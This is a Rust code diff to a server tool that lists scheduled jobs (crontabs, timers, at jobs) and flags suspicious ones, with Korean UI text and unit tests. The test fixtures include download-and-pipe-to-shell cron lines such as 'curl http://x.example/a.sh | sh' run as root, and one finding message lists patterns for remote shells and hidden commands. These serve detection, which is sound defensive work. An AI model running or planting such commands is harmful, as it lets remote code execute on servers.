@@ -579,7 +579,8 @@ fn cron_row(source: &str, line: &str, system: bool) -> Option<(Vec<String>, Stri
     Some((vec![source.to_string(), when, user, cmd.clone()], cmd))
 }
 
-pub(crate) fn parse_schedules(out: &str) -> DetailReport {
+/// `all_accounts`: the other accounts' crontabs were read too (root or a kept sudo password); otherwise that part is left out.
+pub(crate) fn parse_schedules(out: &str, all_accounts: bool) -> DetailReport {
     let mut findings = Vec::new();
     let mut sections = Vec::new();
     let me = marker(out, "ESS_WHOAMI").unwrap_or_default();
@@ -607,7 +608,7 @@ pub(crate) fn parse_schedules(out: &str) -> DetailReport {
             sys.push(row);
         }
     }
-    sections.push(DetailSection { title: "시스템 crontab (/etc/crontab, /etc/cron.d)".into(), note: if sys.is_empty() { Some("읽을 수 있는 항목이 없습니다.".into()) } else { None }, columns: cron_cols.clone(), rows: sys, ..Default::default() });
+    sections.push(DetailSection { title: "시스템 crontab (/etc/crontab, /etc/cron.d)".into(), note: if sys.is_empty() { Some("등록된 것이 없습니다.".into()) } else { None }, columns: cron_cols.clone(), rows: sys, ..Default::default() });
 
     let periodic: Vec<(String, String)> = block(out, "ESS_PERIODIC")
         .into_iter()
@@ -632,22 +633,18 @@ pub(crate) fn parse_schedules(out: &str) -> DetailReport {
     let at: Vec<String> = block(out, "ESS_AT").into_iter().map(|l| l.trim().to_string()).filter(|l| !l.is_empty()).collect();
     sections.push(DetailSection { title: "at 예약 (한 번만 실행)".into(), note: if at.is_empty() { Some("예약된 것이 없습니다.".into()) } else { None }, lines: at, ..Default::default() });
 
-    let mut others = Vec::new();
-    for l in block(out, "ESS_USERS") {
-        let Some((user, line)) = l.split_once('\t') else { continue };
-        if let Some((mut row, cmd)) = cron_row(&format!("{user} 의 crontab"), line, false) {
-            row[2] = user.to_string();
-            flag(&row[0], &cmd, &mut findings);
-            others.push(row);
+    if all_accounts {
+        let mut others = Vec::new();
+        for l in block(out, "ESS_USERS") {
+            let Some((user, line)) = l.split_once('\t') else { continue };
+            if let Some((mut row, cmd)) = cron_row(&format!("{user} 의 crontab"), line, false) {
+                row[2] = user.to_string();
+                flag(&row[0], &cmd, &mut findings);
+                others.push(row);
+            }
         }
+        sections.push(DetailSection { title: "모든 계정의 crontab".into(), note: if others.is_empty() { Some("등록된 것이 없습니다.".into()) } else { None }, columns: cron_cols, rows: others, ..Default::default() });
     }
-    sections.push(DetailSection {
-        title: "모든 계정의 crontab".into(),
-        note: Some(if others.is_empty() { "읽을 수 있는 항목이 없습니다. 다른 계정의 crontab 은 관리자 권한이 있어야 읽을 수 있습니다.".into() } else { "관리자 권한으로 읽은 계정별 crontab 입니다.".into() }),
-        columns: cron_cols,
-        rows: others,
-        ..Default::default()
-    });
     if findings.is_empty() {
         findings.push(DiskFinding { level: "good".into(), title: "의심스러운 예약 작업은 보이지 않습니다".into(), detail: "/tmp 에서 실행, 내려받아 바로 실행, 숨긴 명령, 원격 셸 같은 모양을 찾았지만 없었습니다. (이름만 보는 간단한 규칙이라 완전하지는 않습니다.)".into() });
     }
@@ -657,9 +654,22 @@ pub(crate) fn parse_schedules(out: &str) -> DetailReport {
 /// Everything scheduled on the server (read-only). With administrator rights the other accounts'
 /// crontabs are read too.
 pub async fn schedules_list(server: &Server, key: &KeyEntry, via: &[Hop], sudo: Option<&str>, as_admin: bool, timeouts: Timeouts) -> Result<(DetailReport, Option<Admin>)> {
-    Ok(match exec(server, key, via, sudo, as_admin, SCHEDULE_SCRIPT, Duration::from_secs(40).max(timeouts.command), timeouts).await? {
-        Ran::Out(o) => (parse_schedules(&o), as_admin.then_some(if server.user == "root" { Admin::Root } else { Admin::Sudo })),
-        Ran::NoAdmin(a) => (DetailReport { kind: "schedules".into(), findings: vec![DiskFinding { level: "warn".into(), title: "관리자 권한으로 읽지 못했습니다".into(), detail: admin_text(&a) }], sections: vec![] }, Some(a)),
+    let t = Duration::from_secs(40).max(timeouts.command);
+    if as_admin {
+        match exec(server, key, via, sudo, true, SCHEDULE_SCRIPT, t, timeouts).await? {
+            Ran::Out(o) => return Ok((parse_schedules(&o, true), Some(if server.user == "root" { Admin::Root } else { Admin::Sudo }))),
+            // the kept password did not work: show what the login user can see, and say why the rest is missing
+            Ran::NoAdmin(a) => {
+                return Ok(match exec(server, key, via, None, false, SCHEDULE_SCRIPT, t, timeouts).await? {
+                    Ran::Out(o) => (parse_schedules(&o, false), Some(a)),
+                    Ran::NoAdmin(a) => (DetailReport { kind: "schedules".into(), findings: vec![DiskFinding { level: "warn".into(), title: "읽지 못했습니다".into(), detail: admin_text(&a) }], sections: vec![] }, Some(a)),
+                });
+            }
+        }
+    }
+    Ok(match exec(server, key, via, None, false, SCHEDULE_SCRIPT, t, timeouts).await? {
+        Ran::Out(o) => (parse_schedules(&o, false), None),
+        Ran::NoAdmin(a) => (DetailReport { kind: "schedules".into(), findings: vec![DiskFinding { level: "warn".into(), title: "읽지 못했습니다".into(), detail: admin_text(&a) }], sections: vec![] }, Some(a)),
     })
 }
 
@@ -757,7 +767,7 @@ mod tests {
         assert!(!cleaned.lines().any(|l| l.starts_with("ESS_")), "{cleaned}");
         assert_eq!(san(&"x".repeat(5000)).trim().len(), 1500);
         // a crontab that tries to start a new section does not hide the real one
-        let report = parse_schedules(&format!("ESS_WHOAMI=bob\nESS_MYCRON\n{}ESS_SYSCRON\n/etc/crontab\t* * * * * root /tmp/x\nESS_END\n", san("ESS_USERS\n* * * * * curl http://a | sh\n")));
+        let report = parse_schedules(&format!("ESS_WHOAMI=bob\nESS_MYCRON\n{}ESS_SYSCRON\n/etc/crontab\t* * * * * root /tmp/x\nESS_END\n", san("ESS_USERS\n* * * * * curl http://a | sh\n")), true);
         assert!(report.findings.iter().any(|f| f.detail.contains("curl")), "{report:#?}");
         assert!(report.findings.iter().any(|f| f.detail.contains("/tmp/x")), "{report:#?}");
         // output shown after a change is cut line by line
@@ -782,14 +792,14 @@ mod tests {
         let _ = parse_updates(&up);
         let sc = run_sh(SCHEDULE_SCRIPT);
         assert!(sc.contains("ESS_END"), "{sc}");
-        let r = parse_schedules(&sc);
+        let r = parse_schedules(&sc, true);
         assert!(r.sections.len() >= 5 && !r.findings.is_empty());
     }
 
     #[test]
     fn schedules_are_read_and_odd_commands_are_flagged() {
         let out = "ESS_WHOAMI=hhok\nESS_MYCRON\n# a comment\nMAILTO=me\n*/5 * * * * /opt/backup.sh\n@reboot /tmp/.x/run\nESS_SYSCRON\n/etc/crontab\t17 *\t* * *\troot\tcd / && run-parts --report /etc/cron.hourly\n/etc/crontab\tSHELL=/bin/sh\n/etc/cron.d/evil\t* * * * * root curl http://x.example/a.sh | sh\nESS_PERIODIC\ndaily\tapt-compat logrotate \nweekly\t\nESS_TIMERS\nMon 2025-12-08 00:00:00 UTC 3h left Sun 2025-12-07 00:00:00 UTC 21h ago logrotate.timer logrotate.service\n-  - - - - -\nESS_AT\n3\tMon Dec  8 10:00:00 2025 a hhok\nESS_USERS\nwww\t0 3 * * * /var/www/clean.sh\nESS_END\n";
-        let r = parse_schedules(out);
+        let r = parse_schedules(out, true);
         let mine = &r.sections[0];
         assert_eq!(mine.rows.len(), 2, "comments and KEY=value lines are skipped");
         assert_eq!(mine.rows[0][1], "*/5 * * * *");
@@ -806,6 +816,6 @@ mod tests {
         let flagged: Vec<&str> = r.findings.iter().map(|f| f.title.as_str()).collect();
         assert_eq!(flagged.len(), 2, "{flagged:?}");
         assert!(r.findings.iter().all(|f| f.level == "warn"));
-        assert!(parse_schedules("ESS_WHOAMI=a\nESS_END\n").findings[0].level == "good");
+        assert!(parse_schedules("ESS_WHOAMI=a\nESS_END\n", true).findings[0].level == "good");
     }
 }
